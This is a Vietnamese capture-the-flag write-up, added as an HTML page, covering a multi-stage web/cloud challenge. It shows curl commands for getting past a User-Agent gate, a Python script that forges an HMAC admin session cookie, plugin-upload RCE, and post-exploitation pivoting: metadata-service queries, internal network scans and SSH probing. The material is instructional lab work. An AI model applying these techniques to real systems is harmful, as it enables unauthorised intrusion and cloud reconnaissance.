@@ -1,0 +1,440 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="theme-color" content="#090b0b">
+  <title>Let This Come To All Of You | Hoang Ngoc Lam</title>
+  <meta name="description" content="Nhật ký điều tra nhiều stage: bypass 403, forge session, plugin RCE, nhận diện decoy và pivot vào metadata/internal network.">
+  <link rel="stylesheet" href="../../../static/css/writeup.css">
+</head>
+<body>
+  <div class="noise" aria-hidden="true"></div>
+  <header class="article-header">
+    <a class="brand" href="../../../">HL<span>//</span>SEC</a>
+    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+  </header>
+  <main>
+    <section class="article-hero">
+      <div class="article-kicker"><span>LYKN CTF 2026</span><span>Web / Cloud</span></div>
+      <h1>Let This Come To All Of You</h1>
+      <p class="article-summary">Nhật ký điều tra nhiều stage: bypass 403, forge session, plugin RCE, nhận diện decoy và pivot vào metadata/internal network.</p>
+      <div class="article-meta">
+        <span>2026-07-19</span>
+        <span>22 phút</span>
+        <span>Research</span>
+        <span>Chưa xác nhận final flag</span>
+      </div>
+      <div class="skill-tags"><span>Session forgery</span><span>RCE</span><span>Metadata</span><span>Pivoting</span><span>OSINT</span></div>
+    </section>
+    
+    <div class="article-layout">
+      <article class="writeup-body"><blockquote>
+<p><strong>Trạng thái tài liệu:</strong> bản writeup kỹ thuật dựa trên toàn bộ dữ kiện/log/screenshot hiện có trong quá trình giải. Ở thời điểm đóng gói, mình đã khai thác được Stage 1, đọc được <code>flag.txt</code> giả, pivot/recon được metadata và next-server hint, nhưng <strong>chưa xác nhận final flag thật</strong>. Phần cuối ghi rõ hướng tiếp theo để hoàn thiện khi có thêm dữ kiện.</p>
+</blockquote>
+<h2 id="1-tom-tat-nhanh">1. Tóm tắt nhanh</h2>
+<p>Challenge yêu cầu “Find one strange participant in the discord server then begin to start the challenge”. Sau chuỗi hint từ Discord, mình tìm được web target đầu tiên chạy một giao diện giả WHM/cPanel. Root path bị chặn <code>403 Forbidden</code> với hint tiếng Việt:</p>
+<pre><code class="language-text">Vòng thạch anh vuốt ve màn đêm
+</code></pre>
+<p>Hint này dẫn tới artist <strong>Ayase</strong>, từ đó bypass gate bằng <code>User-Agent: ayase/1.0</code>. Sau khi vào được WHM, bài tiếp tục có session dạng <code>base64(json).hmac_sha256</code>, cần forge role <code>admin</code> bằng key suy ra từ host:</p>
+<pre><code class="language-text">sha256(&quot;whm.ayase-internal.corp:whmtoken_v2&quot;).digest()[:32]
+</code></pre>
+<p>Sau khi có admin session, tính năng upload plugin <code>.py</code> cho phép RCE trong container. Đọc <code>/app/flag.txt</code> chỉ ra fake flag và fake breadcrumb sang <code>141.95.107.14:8443</code>. Sau đó mình chứng minh <code>8443</code> là decoy, <code>7001</code> chỉ trả Flask 404, còn hướng tiếp theo nhiều khả năng nằm ở metadata/internal network/Discord participant.</p>
+<h2 id="2-bang-chung-hinh-anh">2. Bằng chứng hình ảnh</h2>
+<h3 id="21-challenge-tren-ctfd">2.1 Challenge trên CTFd</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/01_challenge_modal.png" alt="Challenge modal"></p>
+<p>Challenge có mô tả rất ngắn: tìm một participant lạ trong Discord rồi bắt đầu challenge. Đây là clue quan trọng vì bài không chỉ là web thuần túy, mà có lớp OSINT/Discord.</p>
+<h3 id="22-breadcrumb-stage-5-tu-discord">2.2 Breadcrumb Stage 5 từ Discord</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/02_discord_stage5_breadcrumb.png" alt="Discord breadcrumb"></p>
+<p>Sau các crypto piece trước đó, Discord đưa target:</p>
+<pre><code class="language-text">Stage 5 - Web Server Challenge
+Target: http://15.235.202.47:7001/
+Exploit the server and read flag.txt.
+(Not the real flag - a breadcrumb.)
+</code></pre>
+<p>Dòng “Not the real flag - a breadcrumb” phải được giữ trong đầu: mục tiêu đầu tiên chưa chắc chứa flag thật.</p>
+<h3 id="23-403-ban-dau-va-hint-tieng-viet">2.3 403 ban đầu và hint tiếng Việt</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/03_initial_403_vietnamese_hint.png" alt="403 hint"></p>
+<p>Root path trả:</p>
+<pre><code class="language-text">403 Forbidden
+
+Vòng thạch anh vuốt ve màn đêm
+</code></pre>
+<p>Đây không phải lỗi random. Nó là một hint nghệ thuật/âm nhạc.</p>
+<h3 id="24-recon-endpoint-ban-dau">2.4 Recon endpoint ban đầu</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/04_dirsearch_health_login.png" alt="dirsearch"></p>
+<p>Dirsearch chỉ thấy:</p>
+<pre><code class="language-text">/health
+/login
+</code></pre>
+<p>Attack surface rất nhỏ, nên không nên brute-force path quá nhiều. Phải đọc response/header/source.</p>
+<h3 id="25-trang-login-whm">2.5 Trang login WHM</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/05_whm_login_page.png" alt="WHM Login"></p>
+<p>Trang login có note:</p>
+<pre><code class="language-text">WHM Session Manager v3.4 — Tokens are node-bound.
+</code></pre>
+<p>Source HTML cho thấy form JS gửi JSON tới <code>/login</code> và set <code>User-Agent: ayase/1.0</code>.</p>
+<h3 id="26-health-endpoint">2.6 Health endpoint</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/06_health_version.png" alt="Health endpoint"></p>
+<p><code>/health</code> trả version:</p>
+<pre><code class="language-json">{&quot;status&quot;:&quot;ok&quot;,&quot;version&quot;:&quot;11.109.9001.1&quot;}
+</code></pre>
+<p>Header HTTP còn lộ:</p>
+<pre><code class="language-text">X-WHM-Node: whm.ayase-internal.corp
+X-Powered-By: WHM Session Manager v3.4
+Server: Werkzeug/3.1.8 Python/3.11.15
+</code></pre>
+<h3 id="27-hint-artistkey">2.7 Hint artist/key</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/07_discord_youtube_hint.png" alt="Youtube/Ayase hint"></p>
+<p>BTC gợi ý tìm bài “Vòng Thạch Anh Vuốt Ve Màn Đêm”, artist có thể là key. Bài này dẫn đến Ayase/Yoru Naderu Menou. Từ đó thử đưa <code>ayase</code> vào header, đặc biệt là User-Agent.</p>
+<h3 id="28-hint-session-key">2.8 Hint session key</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/08_discord_session_key_hint.png" alt="Session key hint"></p>
+<p>BTC tiếp tục gợi ý:</p>
+<pre><code class="language-text">Whm will use ... host.... + &quot;:whmtoken_v2&quot; as a session key
+</code></pre>
+<p>Kết hợp với header <code>X-WHM-Node: whm.ayase-internal.corp</code>, suy ra key ký session.</p>
+<h3 id="29-hint-khong-co-port-8443">2.9 Hint “không có port 8443”</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/09_no_8443_hint.png" alt="No port 8443 hint"></p>
+<p>Sau khi đọc fake flag, server gợi ý <code>141.95.107.14:8443</code>. BTC xác nhận không có port 8443. Điều này giúp tránh sa lầy vào scan sai hướng.</p>
+<h3 id="210-hint-discord-participant-moi">2.10 Hint Discord participant mới</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/10_discord_channel_user_bio_role_hint.png" alt="Channel User Biography Role hint"></p>
+<p>Hint mới nhắc tới:</p>
+<pre><code class="language-text">Channel, User, Biography, Role
+Parsley, Sage, Rosemary, Thyme, Lavender?
+</code></pre>
+<p>Bộ Parsley/Sage/Rosemary/Thyme gợi tới “Scarborough Fair”; Lavender là thành phần lạ. Đây kéo hướng giải quay lại Discord participant/profile/role/bio.</p>
+<h3 id="211-token-la-access-key-cua-next-server">2.11 Token là access key của next server</h3>
+<p><img src="../../../static/img/lyknctf/let-this-come-to-all-of-you/assets/11_haru_token_access_key_hint.png" alt="Haru access key hint"></p>
+<p>Haru xác nhận:</p>
+<pre><code class="language-text">You see the next server?
+That token is the access key of next server
+</code></pre>
+<p>Vậy token trong fake flag không phải để submit trực tiếp, mà là access key cho chặng sau.</p>
+<h2 id="3-recon-va-phat-hien-ban-dau">3. Recon và phát hiện ban đầu</h2>
+<p>Target đầu:</p>
+<pre><code class="language-bash">BASE=&quot;http://15.235.202.47:7001&quot;
+</code></pre>
+<p>Root path:</p>
+<pre><code class="language-bash">curl -i &quot;$BASE/&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">HTTP/1.1 403 FORBIDDEN
+X-WHM-Node: whm.ayase-internal.corp
+X-Powered-By: WHM Session Manager v3.4
+
+403 Forbidden
+
+Vòng thạch anh vuốt ve màn đêm
+</code></pre>
+<p>Dirsearch:</p>
+<pre><code class="language-bash">dirsearch -u http://15.235.202.47:7001/
+</code></pre>
+<p>Kết quả đáng chú ý:</p>
+<pre><code class="language-text">200 /health
+200 /login
+</code></pre>
+<p>Bài có ít endpoint, nên thay vì brute force dài, mình tập trung vào:</p>
+<ul>
+<li>Header lộ host nội bộ.</li>
+<li>Nội dung HTML của <code>/login</code>.</li>
+<li>Hint tiếng Việt trong 403.</li>
+</ul>
+<h2 id="4-bypass-lop-403-bang-user-agent">4. Bypass lớp 403 bằng User-Agent</h2>
+<p>Login HTML có JS:</p>
+<pre><code class="language-javascript">fetch(&#39;/login&#39;, {
+  method:&#39;POST&#39;,
+  headers:{&#39;Content-Type&#39;:&#39;application/json&#39;,&#39;User-Agent&#39;:&#39;ayase/1.0&#39;},
+  body:JSON.stringify(Object.fromEntries(fd))
+})
+</code></pre>
+<p>Sau khi hiểu hint “Vòng thạch anh...” dẫn tới Ayase, request hợp lệ cần:</p>
+<pre><code class="language-bash">-H &quot;Host: whm.ayase-internal.corp&quot;
+-A &quot;ayase/1.0&quot;
+</code></pre>
+<p>Login đúng format:</p>
+<pre><code class="language-bash">curl -i -c c.txt \
+  -H &quot;Host: whm.ayase-internal.corp&quot; \
+  -A &quot;ayase/1.0&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  --data &#39;{&quot;username&quot;:&quot;root&quot;,&quot;password&quot;:&quot;ragnarok&quot;}&#39; \
+  &quot;$BASE/login&quot;
+</code></pre>
+<p>Server trả cookie:</p>
+<pre><code class="language-text">Set-Cookie: whm_session=&lt;base64_json&gt;.&lt;hmac&gt;
+</code></pre>
+<p>Decode payload:</p>
+<pre><code class="language-bash">C=$(awk &#39;/whm_session/{print $7}&#39; c.txt | tail -n1)
+echo &quot;$C&quot; | cut -d. -f1 | base64 -d 2&gt;/dev/null
+</code></pre>
+<p>Ví dụ:</p>
+<pre><code class="language-json">{&quot;user&quot;:&quot;root&quot;,&quot;role&quot;:&quot;user&quot;,&quot;ts&quot;:1783411092}
+</code></pre>
+<p>Dù login với username nào, role vẫn là <code>user</code>. Vậy phải tấn công session.</p>
+<h2 id="5-forge-admin-session">5. Forge admin session</h2>
+<p>Session có dạng:</p>
+<pre><code class="language-text">base64url(json).hmac_sha256
+</code></pre>
+<p>BTC hint rằng WHM dùng:</p>
+<pre><code class="language-text">host + &quot;:whmtoken_v2&quot;
+</code></pre>
+<p>làm session key. Từ header:</p>
+<pre><code class="language-text">X-WHM-Node: whm.ayase-internal.corp
+</code></pre>
+<p>suy ra key:</p>
+<pre><code class="language-python">key = hashlib.sha256(b&quot;whm.ayase-internal.corp:whmtoken_v2&quot;).digest()[:32]
+</code></pre>
+<p>Script forge admin cookie:</p>
+<pre><code class="language-python">import base64, hashlib, hmac, json, time
+
+HOST = &quot;whm.ayase-internal.corp&quot;
+KEY = hashlib.sha256((HOST + &quot;:whmtoken_v2&quot;).encode()).digest()[:32]
+
+payload = {
+    &quot;user&quot;: &quot;root&quot;,
+    &quot;role&quot;: &quot;admin&quot;,
+    &quot;ts&quot;: int(time.time())
+}
+
+b64 = base64.urlsafe_b64encode(
+    json.dumps(payload, separators=(&quot;,&quot;, &quot;:&quot;)).encode()
+).decode().rstrip(&quot;=&quot;)
+
+sig = hmac.new(KEY, b64.encode(), hashlib.sha256).hexdigest()
+print(b64 + &quot;.&quot; + sig)
+</code></pre>
+<p>Sau khi set cookie forged, <code>/plugin/run/reader.py</code> chuyển từ <code>403 Forbidden</code> sang <code>200 executed</code>, chứng minh admin session hợp lệ.</p>
+<h2 id="6-upload-plugin-va-rce">6. Upload plugin và RCE</h2>
+<p>Form <code>/plugin/upload</code> ghi rõ:</p>
+<pre><code class="language-html">&lt;input type=&quot;file&quot; name=&quot;plugin&quot; accept=&quot;.py&quot; required&gt;
+&lt;p&gt;Uploaded plugins can be executed via /plugin/run/&amp;lt;filename&amp;gt; — requires admin session.&lt;/p&gt;
+</code></pre>
+<p>Upload plugin <code>.py</code>:</p>
+<pre><code class="language-bash">cat &gt; readflag.py &lt;&lt;&#39;PY&#39;
+print(open(&quot;flag.txt&quot;, &quot;r&quot;).read())
+PY
+
+curl -i \
+  -H &quot;Host: whm.ayase-internal.corp&quot; \
+  -A &quot;ayase/1.0&quot; \
+  -H &quot;Cookie: whm_session=$ADMIN&quot; \
+  -F &quot;plugin=@readflag.py;type=text/x-python&quot; \
+  &quot;$BASE/plugin/upload&quot;
+</code></pre>
+<p>Run plugin:</p>
+<pre><code class="language-bash">curl -s \
+  -H &quot;Host: whm.ayase-internal.corp&quot; \
+  -A &quot;ayase/1.0&quot; \
+  -H &quot;Cookie: whm_session=$ADMIN&quot; \
+  &quot;$BASE/plugin/run/readflag.py&quot; | jq -r &#39;.output&#39;
+</code></pre>
+<p>Kết quả đọc được:</p>
+<pre><code class="language-text">LYKNCTF_FAKE{wh4t_d1d_y0u_3xp3ct_s3ri0usly_lykn}
+
+Server : http://141.95.107.14:8443
+Token  : s3cr3t-4cc3ss-t0k3n-x9z2
+</code></pre>
+<p>Đây là fake flag/breadcrumb, đúng như Discord đã cảnh báo.</p>
+<h2 id="7-doc-source-de-xac-nhan-fake-breadcrumb">7. Đọc source để xác nhận fake breadcrumb</h2>
+<p>Do đã có RCE, có thể đọc source <code>/app/app.py</code>:</p>
+<pre><code class="language-python">print(open(&quot;/app/app.py&quot;, &quot;r&quot;, errors=&quot;ignore&quot;).read())
+</code></pre>
+<p>Đoạn source quan trọng:</p>
+<pre><code class="language-python">WHM_HOSTNAME   = os.environ.get(&quot;WHM_HOSTNAME&quot;, &quot;whm.ayase-internal.corp&quot;)
+_SESSION_KEY   = hashlib.sha256((WHM_HOSTNAME + &quot;:whmtoken_v2&quot;).encode()).digest()[:32]
+
+NEXT_SERVER_HOST  = os.environ.get(&quot;NEXT_SERVER_HOST&quot;,  &quot;141.95.107.14&quot;)
+NEXT_SERVER_PORT  = os.environ.get(&quot;NEXT_SERVER_PORT&quot;,  &quot;8443&quot;)
+NEXT_SERVER_TOKEN = os.environ.get(&quot;NEXT_SERVER_TOKEN&quot;, &quot;s3cr3t-4cc3ss-t0k3n-x9z2&quot;)
+
+FLAG_CONTENT = (
+    &quot;LYKNCTF_FAKE{wh4t_d1d_y0u_3xp3ct_s3ri0usly_lykn}
+
+&quot;
+    f&quot;Server : http://{NEXT_SERVER_HOST}:{NEXT_SERVER_PORT}
+&quot;
+    f&quot;Token  : {NEXT_SERVER_TOKEN}
+&quot;
+)
+</code></pre>
+<p>Recon environment trong container cho thấy không có <code>NEXT_SERVER_*</code>, nên app dùng default hardcoded. Do đó breadcrumb này có thể là decoy.</p>
+<h2 id="8-kiem-chung-decoy-8443-va-y-nghia-afs3-callback">8. Kiểm chứng decoy 8443 và ý nghĩa <code>afs3-callback</code></h2>
+<p>Nmap từ Kali:</p>
+<pre><code class="language-bash">sudo nmap -Pn -sT -p 1-10000 --min-rate 3000 141.95.107.14
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">22/tcp   open  ssh
+7001/tcp open  afs3-callback
+</code></pre>
+<p><code>afs3-callback</code> không phải service thật. Đây chỉ là tên mặc định Nmap gán cho port 7001 theo database service. Khi curl vào port 7001, response thực tế là Flask/Werkzeug:</p>
+<pre><code class="language-text">HTTP/1.1 404 NOT FOUND
+Server: Werkzeug/3.1.8 Python/3.11.15
+</code></pre>
+<p>Kiểm tra từ chính Stage 1 bằng plugin pivot:</p>
+<pre><code class="language-text">141.95.107.14:8443 -&gt; closed/filtered
+141.95.107.14:7001 -&gt; OPEN nhưng HTTP 404
+141.95.107.14:22   -&gt; OPEN SSH
+</code></pre>
+<p>Điều này khớp với hint “There is no port 8443 at all”.</p>
+<h2 id="9-pivotrecon-tu-container-stage-1">9. Pivot/recon từ container Stage 1</h2>
+<p>Do có RCE, mình dùng container Stage 1 như một trạm nhảy để kiểm tra mạng:</p>
+<pre><code class="language-python">import socket
+s = socket.create_connection((&quot;141.95.107.14&quot;, 22), timeout=6)
+print(s.recv(200).decode(errors=&quot;ignore&quot;))
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">SSH-2.0-OpenSSH_10.2p1 Ubuntu-2ubuntu3.2
+</code></pre>
+<p>Từ Kali, thử SSH nhiều user (<code>ctf</code>, <code>lykn</code>, <code>ubuntu</code>, <code>admin</code>, <code>root</code>, <code>ayase</code>) đều trả:</p>
+<pre><code class="language-text">Permission denied (publickey).
+</code></pre>
+<p>Vậy Stage 2 SSH không nhận password thường, chỉ nhận public key.</p>
+<h2 id="10-kiem-tra-container-escapesecrets">10. Kiểm tra container escape/secrets</h2>
+<p>Plugin kiểm tra:</p>
+<ul>
+<li><code>/var/run/docker.sock</code></li>
+<li><code>/run/secrets</code></li>
+<li><code>/root/.ssh</code></li>
+<li><code>/proc/self/mountinfo</code></li>
+<li><code>/proc/1/cgroup</code></li>
+</ul>
+<p>Kết quả:</p>
+<pre><code class="language-text">/var/run/docker.sock -&gt; không tồn tại
+/run/secrets         -&gt; không tồn tại
+/root/.ssh           -&gt; không tồn tại
+Uid: 0 trong container
+Seccomp: 2
+</code></pre>
+<p>Tức container không có Docker socket/private key/secrets mount rõ ràng. Root chỉ là root trong container, chưa có đường escape đơn giản.</p>
+<h2 id="11-openstack-metadata-service">11. OpenStack metadata service</h2>
+<p><code>/etc/resolv.conf</code> có:</p>
+<pre><code class="language-text">nameserver 10.1.0.2
+nameserver 10.1.0.1
+search openstacklocal
+</code></pre>
+<p>Điều này gợi ý môi trường OpenStack. Probe metadata service từ container:</p>
+<pre><code class="language-text">169.254.169.254:80
+</code></pre>
+<p>Các endpoint trả dữ liệu:</p>
+<pre><code class="language-text">/latest/meta-data/
+/openstack/latest
+/openstack/latest/meta_data.json
+</code></pre>
+<p><code>meta_data.json</code> lộ public key name:</p>
+<pre><code class="language-json">{
+  &quot;public_keys&quot;: {
+    &quot;itzdenki&quot;: &quot;ssh-ed25519 AAAAC3... itzdenki2007@gmail.com&quot;
+  },
+  &quot;hostname&quot;: &quot;b2-15-2026-07-01-23-12&quot;,
+  &quot;project_id&quot;: &quot;d6861388323a4ee1a9d7e221e1612508&quot;
+}
+</code></pre>
+<p>Điểm rút ra:</p>
+<ul>
+<li>Username/key name đáng thử: <code>itzdenki</code>.</li>
+<li>Metadata chỉ có public key, không có private key.</li>
+<li>SSH server chỉ nhận publickey, nên cần tìm private key ở nơi khác hoặc hiểu “access key” theo hướng khác.</li>
+</ul>
+<h2 id="12-internal-network-scan">12. Internal network scan</h2>
+<p>Scan <code>10.1.0.0/24</code> từ Stage 1 cho thấy ít nhất:</p>
+<pre><code class="language-text">10.1.0.48:22 OPEN SSH-2.0-OpenSSH_10.2p1 Ubuntu-2ubuntu3.2
+</code></pre>
+<p>Đây có thể là “next server” thật trong mạng nội bộ. Cần kết hợp hint Discord mới để tìm đúng user/key/access flow.</p>
+<h2 id="13-hint-discord-moi-va-huong-suy-luan">13. Hint Discord mới và hướng suy luận</h2>
+<p>Hint:</p>
+<pre><code class="language-text">Channel, User, Biography, Role
+Parsley, Sage, Rosemary, Thyme, Lavender?
+</code></pre>
+<p>Suy luận:</p>
+<ul>
+<li>Challenge ban đầu yêu cầu tìm “strange participant” trong Discord.</li>
+<li>“Channel, User, Biography, Role” chỉ ra nơi cần tìm: tên channel, username, bio/profile, role.</li>
+<li><code>Parsley, Sage, Rosemary, Thyme</code> là bộ herb nổi tiếng trong “Scarborough Fair”.</li>
+<li><code>Lavender</code> là thành phần lạ, có thể là participant/role/bio/channel khác biệt.</li>
+</ul>
+<p>Hint Haru:</p>
+<pre><code class="language-text">That token is the access key of next server
+</code></pre>
+<p>Vậy token fake flag:</p>
+<pre><code class="language-text">s3cr3t-4cc3ss-t0k3n-x9z2
+</code></pre>
+<p>có thể chưa dùng đúng nơi. Nó có thể là:</p>
+<ul>
+<li>passphrase để mở private key tìm được từ participant/bio,</li>
+<li>access key cho endpoint chỉ xuất hiện sau khi tìm đúng channel/user/bio/role,</li>
+<li>secret để xác thực tới next server nội bộ, không phải HTTP header phổ thông.</li>
+</ul>
+<h2 id="14-bai-hoc-pentest-rut-ra">14. Bài học pentest rút ra</h2>
+<h3 id="141-dung-chi-scan-path">14.1 Đừng chỉ scan path</h3>
+<p>Ban đầu attack surface rất nhỏ. Nếu chỉ dirsearch sẽ bế tắc. Header và hint ngôn ngữ tự nhiên quan trọng hơn.</p>
+<h3 id="142-hint-co-the-la-du-lieu-ky-thuat">14.2 Hint có thể là dữ liệu kỹ thuật</h3>
+<p>“Vòng thạch anh vuốt ve màn đêm” không phải text trang trí. Nó dẫn tới artist Ayase, rồi biến thành <code>User-Agent: ayase/1.0</code>.</p>
+<h3 id="143-cookie-signing-phai-doc-dung-format">14.3 Cookie signing phải đọc đúng format</h3>
+<p>Cookie <code>base64(json).hmac</code> có thể forge nếu biết key. Hint <code>host + &quot;:whmtoken_v2&quot;</code> cùng header <code>X-WHM-Node</code> là đủ để tạo admin session.</p>
+<h3 id="144-rce-khong-chi-de-doc-flag">14.4 RCE không chỉ để đọc flag</h3>
+<p>Sau RCE, điều quan trọng là dùng container như trạm pivot:</p>
+<ul>
+<li>đọc source,</li>
+<li>đọc environment,</li>
+<li>scan mạng nội bộ,</li>
+<li>query metadata service,</li>
+<li>phân biệt fake breadcrumb và target thật.</li>
+</ul>
+<h3 id="145-nmap-service-name-khong-phai-su-that-tuyet-doi">14.5 Nmap service name không phải sự thật tuyệt đối</h3>
+<p><code>afs3-callback</code> chỉ là nhãn mặc định cho port 7001. Banner thực tế mới quan trọng: <code>Werkzeug/Flask</code>.</p>
+<h3 id="146-metadata-service-la-nguon-thong-tin-cuc-manh">14.6 Metadata service là nguồn thông tin cực mạnh</h3>
+<p>Trong cloud/OpenStack, <code>169.254.169.254</code> có thể lộ:</p>
+<ul>
+<li>hostname,</li>
+<li>project id,</li>
+<li>public keys,</li>
+<li>network data,</li>
+<li>user-data/vendor-data.</li>
+</ul>
+<p>Đây là tư duy quan trọng khi đi từ web RCE sang cloud/internal recon.</p>
+<h2 id="15-trang-thai-hien-tai-va-todo-de-hoan-thien-final-solve">15. Trạng thái hiện tại và TODO để hoàn thiện final solve</h2>
+<p>Đã hoàn thành:</p>
+<ul>
+<li>Bypass 403 bằng Ayase User-Agent.</li>
+<li>Forge admin session.</li>
+<li>Upload plugin và RCE.</li>
+<li>Đọc source <code>/app/app.py</code>.</li>
+<li>Xác nhận <code>/app/flag.txt</code> là fake breadcrumb.</li>
+<li>Chứng minh <code>8443</code> là decoy.</li>
+<li>Pivot từ container để kiểm tra public/internal network.</li>
+<li>Query OpenStack metadata.</li>
+<li>Xác định SSH publickey-only và key name <code>itzdenki</code>.</li>
+<li>Nhận hint mới về Discord participant và token là access key.</li>
+</ul>
+<p>Chưa hoàn thành:</p>
+<ul>
+<li>Chưa tìm ra final flag thật.</li>
+<li>Chưa xác định chính xác cách dùng token <code>s3cr3t-4cc3ss-t0k3n-x9z2</code> với next server.</li>
+<li>Cần tiếp tục điều tra Discord: Channel/User/Biography/Role với bộ Parsley/Sage/Rosemary/Thyme/Lavender.</li>
+</ul>
+<p>Câu hỏi/hướng hỏi BTC hợp lý:</p>
+<pre><code class="language-text">Em đã RCE được Stage 1, đọc được fake flag, xác nhận 8443 là decoy, query được OpenStack metadata và thấy SSH publickey-only. Token trong fake flag được xác nhận là access key của next server. Em nên tìm access key usage ở Discord participant theo Channel/User/Bio/Role đúng không?
+</code></pre>
+<h2 id="16-appendix-lenh-chinh">16. Appendix lệnh chính</h2>
+<p>Xem thêm file:</p>
+<pre><code class="language-text">appendix/commands.md
+logs/latest_terminal_log.txt
+</code></pre>
+</article>
+      <nav class="article-toc" aria-label="Mục lục">
+    <p class="toc-eyebrow">Mục lục bài viết</p>
+    <ol>
+      <li class="toc-level-2"><a href="#1-tom-tat-nhanh">1. Tóm tắt nhanh</a></li><li class="toc-level-2"><a href="#2-bang-chung-hinh-anh">2. Bằng chứng hình ảnh</a></li><li class="toc-level-3"><a href="#21-challenge-tren-ctfd">2.1 Challenge trên CTFd</a></li><li class="toc-level-3"><a href="#22-breadcrumb-stage-5-tu-discord">2.2 Breadcrumb Stage 5 từ Discord</a></li><li class="toc-level-3"><a href="#23-403-ban-dau-va-hint-tieng-viet">2.3 403 ban đầu và hint tiếng Việt</a></li><li class="toc-level-3"><a href="#24-recon-endpoint-ban-dau">2.4 Recon endpoint ban đầu</a></li><li class="toc-level-3"><a href="#25-trang-login-whm">2.5 Trang login WHM</a></li><li class="toc-level-3"><a href="#26-health-endpoint">2.6 Health endpoint</a></li><li class="toc-level-3"><a href="#27-hint-artistkey">2.7 Hint artist/key</a></li><li class="toc-level-3"><a href="#28-hint-session-key">2.8 Hint session key</a></li><li class="toc-level-3"><a href="#29-hint-khong-co-port-8443">2.9 Hint “không có port 8443”</a></li><li class="toc-level-3"><a href="#210-hint-discord-participant-moi">2.10 Hint Discord participant mới</a></li><li class="toc-level-3"><a href="#211-token-la-access-key-cua-next-server">2.11 Token là access key của next server</a></li><li class="toc-level-2"><a href="#3-recon-va-phat-hien-ban-dau">3. Recon và phát hiện ban đầu</a></li><li class="toc-level-2"><a href="#4-bypass-lop-403-bang-user-agent">4. Bypass lớp 403 bằng User-Agent</a></li><li class="toc-level-2"><a href="#5-forge-admin-session">5. Forge admin session</a></li><li class="toc-level-2"><a href="#6-upload-plugin-va-rce">6. Upload plugin và RCE</a></li><li class="toc-level-2"><a href="#7-doc-source-de-xac-nhan-fake-breadcrumb">7. Đọc source để xác nhận fake breadcrumb</a></li><li class="toc-level-2"><a href="#8-kiem-chung-decoy-8443-va-y-nghia-afs3-callback">8. Kiểm chứng decoy 8443 và ý nghĩa afs3-callback</a></li><li class="toc-level-2"><a href="#9-pivotrecon-tu-container-stage-1">9. Pivot/recon từ container Stage 1</a></li><li class="toc-level-2"><a href="#10-kiem-tra-container-escapesecrets">10. Kiểm tra container escape/secrets</a></li><li class="toc-level-2"><a href="#11-openstack-metadata-service">11. OpenStack metadata service</a></li><li class="toc-level-2"><a href="#12-internal-network-scan">12. Internal network scan</a></li><li class="toc-level-2"><a href="#13-hint-discord-moi-va-huong-suy-luan">13. Hint Discord mới và hướng suy luận</a></li><li class="toc-level-2"><a href="#14-bai-hoc-pentest-rut-ra">14. Bài học pentest rút ra</a></li><li class="toc-level-3"><a href="#141-dung-chi-scan-path">14.1 Đừng chỉ scan path</a></li><li class="toc-level-3"><a href="#142-hint-co-the-la-du-lieu-ky-thuat">14.2 Hint có thể là dữ liệu kỹ thuật</a></li><li class="toc-level-3"><a href="#143-cookie-signing-phai-doc-dung-format">14.3 Cookie signing phải đọc đúng format</a></li><li class="toc-level-3"><a href="#144-rce-khong-chi-de-doc-flag">14.4 RCE không chỉ để đọc flag</a></li><li class="toc-level-3"><a href="#145-nmap-service-name-khong-phai-su-that-tuyet-doi">14.5 Nmap service name không phải sự thật tuyệt đối</a></li><li class="toc-level-3"><a href="#146-metadata-service-la-nguon-thong-tin-cuc-manh">14.6 Metadata service là nguồn thông tin cực mạnh</a></li><li class="toc-level-2"><a href="#15-trang-thai-hien-tai-va-todo-de-hoan-thien-final-solve">15. Trạng thái hiện tại và TODO để hoàn thiện final solve</a></li><li class="toc-level-2"><a href="#16-appendix-lenh-chinh">16. Appendix lệnh chính</a></li>
+    </ol>
+  </nav>
+    </div>
+    <aside class="scope-note">
+      <strong>Phạm vi đạo đức.</strong>
+      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
+    </aside>
+  </main>
+  <footer>
+    <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
+    <a href="mailto:lamnhoang7805@gmail.com">lamnhoang7805@gmail.com</a>
+  </footer>
+</body>
+</html>
